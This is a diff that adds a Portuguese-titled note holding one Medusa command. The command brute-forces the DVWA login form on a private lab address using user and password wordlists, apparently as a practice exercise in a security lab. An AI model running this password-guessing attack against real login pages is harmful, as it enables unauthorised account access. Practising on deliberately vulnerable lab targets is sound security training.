@@ -1,0 +1,2 @@
+# Ataque em formulário web com Medusa
+medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/simples.txt -M web-form -m FORM:/dvwa/login.php:username=^USER^&password=^PASS^:F=Login:SUCCESS=Welcome
